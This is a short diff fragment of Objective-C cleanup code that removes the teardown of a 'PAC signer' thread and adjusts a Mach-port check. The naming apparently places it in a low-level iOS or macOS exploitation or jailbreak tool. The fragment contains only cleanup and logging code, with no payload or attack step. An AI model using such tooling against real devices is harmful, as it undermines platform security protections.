-    if (!targetParked && !helperReleaseSafe && (MACH_PORT_VALID(dummyThreadMach) || MACH_PORT_VALID(pacSigner.thread))) {
+    if (!targetParked && !helperReleaseSafe && MACH_PORT_VALID(dummyThreadMach)) {
         helperReleaseSafe = RCQuiesceTransport(180000, logger, NULL, @"cleanup-helpers");
     }
     if (MACH_PORT_VALID(selfThreadMach)) {
@@ -1592,14 +1335,6 @@ cleanup:
         } else {
             gRCDuoWorkerIOQuarantined = YES;
             RCLog(logger, @"RC DUO CLEANUP dummy_quarantined=1 reason=mutex-or-unload-unproven reboot_required=1");
-        }
-    }
-    if (MACH_PORT_VALID(pacSigner.thread)) {
-        if (helperReleaseSafe) {
-            RCDestroyPACSigner(&pacSigner);
-        } else {
-            gRCDuoWorkerIOQuarantined = YES;
-            RCLog(logger, @"RC DUO CLEANUP pac_signer_quarantined=1 reboot_required=1");
         }
     }
     if (!actionsMayBeInstalled) RCDestroyPort(exceptionPort);
